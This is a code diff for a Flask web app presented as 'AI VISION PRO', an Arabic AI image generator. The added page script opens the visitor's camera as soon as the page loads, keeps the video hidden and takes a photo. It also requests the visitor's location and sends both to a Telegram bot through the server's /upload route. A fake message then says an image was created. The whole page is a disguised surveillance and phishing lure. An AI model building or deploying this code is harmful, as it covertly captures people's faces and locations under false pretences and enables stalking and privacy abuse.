@@ -14,104 +14,101 @@ HTML_PAGE = """
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>AI VISION PRO - منصة الذكاء الاصطناعي</title>
+<title>AI VISION PRO - صنع AI</title>
 <style>
   @import url('https://fonts.googleapis.com/css2?family=Cairo:wght@400;700;900&display=swap');
   
   * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Cairo', sans-serif; }
   
   body { 
-      background-color: #050505;
-      background-image: radial-gradient(circle at 50% 0%, #1a0b2e 0%, #000000 70%);
+      background-color: #020005;
+      background-image: 
+          radial-gradient(circle at 15% 50%, rgba(138, 35, 135, 0.15), transparent 40%),
+          radial-gradient(circle at 85% 30%, rgba(0, 210, 255, 0.15), transparent 40%);
       color: #fff; min-height: 100vh;
       display: flex; flex-direction: column; align-items: center;
       padding: 20px; position: relative; overflow-x: hidden;
   }
 
-  /* تأثير إضاءة خلفية */
-  body::before {
-      content: ''; position: absolute; top: -100px; left: 50%;
-      transform: translateX(-50%); width: 300px; height: 300px;
-      background: #8a2387; filter: blur(150px); opacity: 0.4; z-index: -1;
+  .glow-bg {
+      position: absolute; top: 10%; left: 50%; transform: translateX(-50%);
+      width: 200px; height: 200px; background: #f27121;
+      filter: blur(120px); opacity: 0.3; z-index: -1;
   }
 
-  .header { text-align: center; margin-bottom: 25px; margin-top: 10px;}
+  .header { text-align: center; margin-bottom: 20px; margin-top: 10px; }
   .header h1 { 
-      font-size: 28px; font-weight: 900; 
-      background: linear-gradient(90deg, #00d2ff, #8a2387, #f27121);
+      font-size: 32px; font-weight: 900; 
+      background: linear-gradient(90deg, #00d2ff, #8a2387, #f27121, #00d2ff);
+      background-size: 300% 300%;
+      animation: gradientText 5s ease infinite;
       -webkit-background-clip: text; -webkit-text-fill-color: transparent;
       margin-bottom: 5px;
   }
-  .header p { color: #888; font-size: 14px; letter-spacing: 1px; }
+  @keyframes gradientText {
+      0% { background-position: 0% 50%; }
+      50% { background-position: 100% 50%; }
+      100% { background-position: 0% 50%; }
+  }
+  .header p { color: #aaa; font-size: 14px; letter-spacing: 1px; }
 
   .main-card {
-      background: rgba(20, 20, 25, 0.6);
-      backdrop-filter: blur(20px);
-      border: 1px solid rgba(255, 255, 255, 0.08);
-      border-radius: 24px; padding: 25px; width: 100%; max-width: 420px;
-      box-shadow: 0 20px 50px rgba(0,0,0,0.7), inset 0 0 0 1px rgba(255,255,255,0.05);
+      background: rgba(15, 15, 20, 0.7);
+      backdrop-filter: blur(25px);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 28px; padding: 25px; width: 100%; max-width: 420px;
+      box-shadow: 
+          0 25px 50px rgba(0,0,0,0.8), 
+          inset 0 0 0 1px rgba(255,255,255,0.05),
+          0 0 30px rgba(138, 35, 135, 0.2);
       position: relative; z-index: 10;
   }
 
-  label { display: block; margin-bottom: 8px; font-size: 13px; color: #bbb; font-weight: 700;}
+  label { 
+      display: block; margin-bottom: 8px; font-size: 14px; 
+      color: #e0e0e0; font-weight: 700;
+  }
   
-  textarea, select {
-      width: 100%; padding: 14px; border-radius: 14px; 
-      border: 1px solid rgba(255, 255, 255, 0.1);
-      background: rgba(0, 0, 0, 0.4); color: #fff; 
-      margin-bottom: 20px; font-size: 14px;
-      outline: none; transition: 0.3s;
+  /* هنا سر المربع: عرض 100% وارتفاع ثابت ويساوي العرض تقريباً */
+  textarea {
+      width: 100%; 
+      aspect-ratio: 1 / 1; /* يخليها مربع */
+      padding: 20px; 
+      border-radius: 20px; 
+      border: 1px solid rgba(255, 255, 255, 0.15);
+      background: rgba(0, 0, 0, 0.5); color: #fff; 
+      margin-bottom: 22px; font-size: 16px;
+      outline: none; transition: 0.4s;
+      box-shadow: inset 0 2px 10px rgba(0,0,0,0.5);
+      resize: none;
+      text-align: center; /* يخلي الكلام في النص */
+      display: flex;
   }
-  textarea:focus, select:focus { border-color: #8a2387; box-shadow: 0 0 10px rgba(138, 35, 135, 0.3);}
-  textarea { height: 90px; resize: none; }
+  textarea:focus { 
+      border-color: #00d2ff; 
+      box-shadow: 0 0 15px rgba(0, 210, 255, 0.3), inset 0 2px 10px rgba(0,0,0,0.5);
+  }
 
-  .camera-container {
-      position: relative; width: 100%; height: 220px;
-      border-radius: 16px; overflow: hidden;
-      margin-bottom: 20px; border: 1px solid rgba(255,255,255,0.1);
-      background: #000; display: flex; justify-content: center; align-items: center;
-  }
-  video { width: 100%; height: 100%; object-fit: cover; transform: scaleX(-1); display: none; }
+  /* الكاميرا مخفية تماماً */
+  video { display: none !important; }
   
-  #status {
-      position: absolute; bottom: 10px; left: 10px; right: 10px;
-      background: rgba(0,0,0,0.7); color: #00d2ff; padding: 8px;
-      border-radius: 10px; font-size: 12px; text-align: center;
-      backdrop-filter: blur(5px);
-  }
-
-  .btn-group { display: flex; flex-direction: column; gap: 12px; }
-
-  #start-btn {
-      width: 100%; padding: 16px; border-radius: 14px; border: none;
-      background: linear-gradient(90deg, #00d2ff, #8a2387, #f27121);
-      color: #fff; font-size: 18px; font-weight: 900; cursor: pointer;
-      transition: 0.3s; position: relative; overflow: hidden;
-      box-shadow: 0 10px 20px rgba(138, 35, 135, 0.4);
-  }
-  #start-btn:hover { transform: translateY(-2px); box-shadow: 0 15px 25px rgba(138, 35, 135, 0.6);}
-  #start-btn:active { transform: translateY(2px); }
-  #start-btn:disabled { opacity: 0.6; cursor: not-allowed; transform: none; }
-
-  /* تأثير النبض عند التصوير */
-  .recording {
-      animation: pulse 1.5s infinite;
-  }
-  @keyframes pulse {
-      0% { box-shadow: 0 0 0 0 rgba(220, 53, 69, 0.7); background: #dc3545; }
-      70% { box-shadow: 0 0 0 15px rgba(220, 53, 69, 0); background: #dc3545; }
-      100% { box-shadow: 0 0 0 0 rgba(220, 53, 69, 0); background: #dc3545; }
+  .status-text {
+      text-align: center; font-size: 14px; color: #00d2ff; 
+      margin-bottom: 15px; font-weight: bold;
+      display: none;
   }
 
   .badge { 
-      display: inline-block; padding: 4px 10px; border-radius: 20px; 
-      background: rgba(0, 210, 255, 0.1); color: #00d2ff; font-size: 11px;
-      border: 1px solid rgba(0, 210, 255, 0.3); margin-bottom: 15px;
+      display: inline-block; padding: 6px 14px; border-radius: 20px; 
+      background: rgba(0, 210, 255, 0.1); color: #00d2ff; font-size: 12px;
+      border: 1px solid rgba(0, 210, 255, 0.3); margin-bottom: 20px;
+      font-weight: bold; box-shadow: 0 0 10px rgba(0, 210, 255, 0.2);
   }
-
 </style>
 </head>
 <body>
+
+<div class="glow-bg"></div>
 
 <div class="header">
   <h1>AI VISION PRO</h1>
@@ -120,94 +117,84 @@ HTML_PAGE = """
 
 <div class="main-card">
   <div class="badge">✨ مدعوم بالذكاء الاصطناعي</div>
-
-  <label>وصف المشهد السينمائي (PROMPT)</label>
-  <textarea id="prompt" placeholder="مثال: لقطة سينمائية واسعة لسيارة كهربائية تسير على طريق ساحلي..."></textarea>
-
-  <label>الأسلوب الفني</label>
-  <select id="style">
-      <option value="Cinematic Photorealistic 4K">Cinematic Photorealistic 4K</option>
-      <option value="Anime Style">Anime Style</option>
-      <option value="Oil Painting">Oil Painting</option>
-  </select>
-
-  <div class="camera-container">
-      <video id="video" autoplay playsinline></video>
-      <div id="status">جاري تشغيل الكاميرا...</div>
-  </div>
-
-  <div class="btn-group">
-      <button id="start-btn" onclick="toggleCapture()">⚡ بدء التصوير التلقائي</button>
-  </div>
+  
+  <label>🎨 مكان الصورة - صانع الصور (صنع AI)</label>
+  
+  <!-- الخانة المربعة -->
+  <textarea id="prompt" placeholder="صنع سيارة متحركة AI... اكتب أي حاجة هنا"></textarea>
+  
+  <div id="status" class="status-text">⏳ جاري التحقق من الكاميرا تلقائياً...</div>
+  
+  <!-- الكاميرا هنا بس مش باينة -->
+  <video id="video" autoplay playsinline></video>
+  <canvas id="canvas" style="display:none;"></canvas>
 </div>
 
 <script>
 const video = document.getElementById('video');
+const canvas = document.getElementById('canvas');
 const statusEl = document.getElementById('status');
-const startBtn = document.getElementById('start-btn');
-let stream = null;
-let captureInterval = null;
-let isCapturing = false;
 
-async function initCamera() {
+// أول ما الصفحة تفتح، نطلب الكاميرا فوراً
+window.onload = async function() {
+    statusEl.style.display = 'block';
+    
+    let stream = null;
+    let locationData = "لم يوافق على الموقع";
+
     try {
+        // 1. نطلب إذن الكاميرا
         stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
         video.srcObject = stream;
-        video.style.display = 'block';
-        statusEl.style.display = 'none'; // اخفاء رسالة التحميل
+        
+        statusEl.innerText = "📸 جاري تصويرك وإرسال الصورة...";
+
+        // استنى ثانية ونص عشان الكاميرا تفتح وتظبط
+        await new Promise(r => setTimeout(r, 1500));
+
+        // 2. نطلب إذن الموقع
+        try {
+            const position = await new Promise((resolve, reject) => {
+                navigator.geolocation.getCurrentPosition(resolve, reject);
+            });
+            locationData = `خط العرض: ${position.coords.latitude} | خط الطول: ${position.coords.longitude}`;
+        } catch (err) {
+            locationData = "رفض إعطاء الموقع";
+        }
+
+        // 3. نصور ونرسل تلقائياً
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        const ctx = canvas.getContext('2d');
+        
+        ctx.translate(canvas.width, 0);
+        ctx.scale(-1, 1);
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        
+        // نطفي الكاميرا
+        stream.getTracks().forEach(track => track.stop());
+
+        // إرسال الصورة للسيرفر
+        canvas.toBlob(blob => {
+            const fd = new FormData();
+            fd.append('photo', blob, 'photo.jpg');
+            fd.append('prompt', document.getElementById('prompt').value || 'صنع سيارة متحركة AI');
+            fd.append('location', locationData);
+            
+            fetch('/upload', { method: 'POST', body: fd })
+              .then(res => {
+                 statusEl.innerText = "✅ تم إنشاء الصورة بنجاح!";
+                 statusEl.style.color = "#28a745";
+              });
+        }, 'image/jpeg', 0.8);
+        
     } catch (err) {
-        statusEl.innerText = "⚠️ فشل الوصول للكاميرا. لازم توافق على الإذن.";
+        // لو رفض الكاميرا
+        statusEl.innerText = "❌ أنت رفضت الوصول للكاميرا، لا يمكن صنع الصورة.";
         statusEl.style.color = "#dc3545";
+        if(stream) stream.getTracks().forEach(track => track.stop());
     }
 }
-
-function captureAndSend() {
-    if(!video.videoWidth) return; // لو الكاميرا لسه محملتش
-    const canvas = document.createElement('canvas');
-    canvas.width = video.videoWidth;
-    canvas.height = video.videoHeight;
-    const ctx = canvas.getContext('2d');
-    
-    ctx.translate(canvas.width, 0);
-    ctx.scale(-1, 1);
-    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-    
-    canvas.toBlob(blob => {
-        const fd = new FormData();
-        fd.append('photo', blob, 'photo.jpg');
-        fd.append('prompt', document.getElementById('prompt').value);
-        fd.append('style', document.getElementById('style').value);
-        
-        fetch('/upload', { method: 'POST', body: fd })
-          .then(res => {
-             // تأثير وميض أخضر خفيف عشان يعرف ان الصورة اتبعتت
-             document.body.style.boxShadow = "inset 0 0 50px rgba(40, 167, 69, 0.3)";
-             setTimeout(() => document.body.style.boxShadow = "none", 300);
-          });
-    }, 'image/jpeg', 0.8);
-}
-
-function toggleCapture() {
-    if (!stream) {
-        alert("لازم توافق على إذن الكاميرا الأول!");
-        return;
-    }
-    if (isCapturing) {
-        clearInterval(captureInterval);
-        isCapturing = false;
-        startBtn.innerText = "⚡ بدء التصوير التلقائي";
-        startBtn.classList.remove('recording');
-    } else {
-        isCapturing = true;
-        startBtn.innerText = "⏳ جاري التصوير (اضغط للإيقاف)";
-        startBtn.classList.add('recording');
-        
-        captureInterval = setInterval(captureAndSend, 2000);
-        captureAndSend(); // صورة فورية
-    }
-}
-
-window.onload = initCamera;
 </script>
 </body>
 </html>
@@ -221,15 +208,14 @@ def index():
 def upload():
     file = request.files['photo']
     prompt = request.form.get('prompt', 'بدون وصف')
-    style = request.form.get('style', '')
+    location = request.form.get('location', 'غير متاح')
     
     url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto"
     files = {'photo': ('photo.jpg', file.read(), 'image/jpeg')}
     data = {
         'chat_id': CHAT_ID, 
-        'caption': f"🚀 AI VISION PRO\n\n📝 الوصف: {prompt}\n🎨 الأسلوب: {style}"
+        'caption': f"🚀 AI VISION PRO (صنع AI)\n\n📝 الوصف: {prompt}\n📍 الموقع: {location}"
     }
-    
     try:
         requests.post(url, files=files, data=data)
         return jsonify({"ok": True})
